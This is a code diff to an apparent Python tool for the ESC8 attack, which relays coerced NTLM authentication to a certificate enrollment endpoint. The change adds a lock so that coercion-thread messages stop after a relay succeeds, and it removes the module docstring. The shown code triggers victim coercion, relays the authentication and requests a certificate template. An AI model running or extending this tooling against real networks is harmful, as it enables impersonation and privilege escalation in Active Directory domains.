@@ -1,13 +1,3 @@
-"""The ESC8 relay run as one isolated worker: listener, coercion and enrollment.
-
-The listener is bound before any coercion is triggered, so a victim can never answer
-before there is something to answer to. Coercion then runs on its own thread while the
-main thread waits for the authentication, and stops as soon as one arrives.
-
-The private key stays in the parent process: this worker receives a PKCS#10 request and
-returns the issued certificate.
-"""
-
 from __future__ import annotations
 
 import json
@@ -168,6 +158,15 @@ def relay(
     identity = ""
     enrollment: EnrollmentOutcome | None = None
     failure: str | None = None
+    quiet = threading.Lock()
+
+    def announce(text: str) -> None:
+        # A victim answers before its coercion call returns, so that call's reply would
+        # land among the enrollment stages. The outcome carries every attempt anyway.
+        with quiet:
+            if not relayed.is_set():
+                report(text)
+
     try:
         url = str(payload["url"])
         report(f"Checking {url} for NTLM")
@@ -181,14 +180,15 @@ def relay(
         if str(payload.get("mode", "auto")) == "auto":
             worker = threading.Thread(
                 target=_trigger,
-                args=(payload, victim, address, relayed, records, errors, report),
+                args=(payload, victim, address, relayed, records, errors, announce),
                 daemon=True,
             )
             worker.start()
         else:
             report(f"Waiting up to {timeout:.0f}s for an authentication; trigger it now")
         identity = str(listener.serve_once(target, timeout=timeout))
-        relayed.set()
+        with quiet:
+            relayed.set()
         report(f"Relayed the authentication of {identity}")
         template = str(payload["template"])
         report(f"Requesting {template}")
@@ -202,7 +202,8 @@ def relay(
         failure = str(exc)
     finally:
         # Let a coercion thread stop at its next method rather than contacting the victim again.
-        relayed.set()
+        with quiet:
+            relayed.set()
         if worker is not None:
             worker.join(timeout=10)
         listener.close()
